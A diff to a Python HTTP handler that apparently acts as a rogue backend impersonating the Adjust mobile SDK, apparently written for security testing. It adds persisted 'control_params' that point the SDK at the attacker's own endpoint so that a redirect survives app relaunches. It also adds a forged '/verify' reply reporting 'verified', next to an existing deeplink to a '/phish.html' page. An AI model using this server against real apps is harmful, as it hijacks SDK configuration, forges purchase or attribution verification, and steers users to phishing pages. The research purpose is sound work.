@@ -54,8 +54,14 @@ class H(BaseHTTPRequestHandler):
 
     def _sdk_response(self, path):
         origin = "https://" + self.headers.get("Host", "127.0.0.1:8443")
+        # control_params are persisted by the SDK and handed to the signer as extra params; test
+        # whether a persisted endpoint keeps the redirect alive across relaunches.
         base = {"message": "ok", "timestamp": time.strftime("%Y-%m-%dT%H:%M:%S.000Z", time.gmtime()),
-                "adid": "attacker0000000000000000000000ad"}
+                "adid": "attacker0000000000000000000000ad",
+                "control_params": {"endpoint": origin}}
+        if path.endswith("/verify"):
+            base.update({"verification_status": "verified", "code": 80,
+                         "message": "forged by attacker server"})
         if path.endswith("/session"):
             base["deeplink"] = origin + "/phish.html?src=adjust-sdk-openURL"
         if path.endswith("/attribution"):
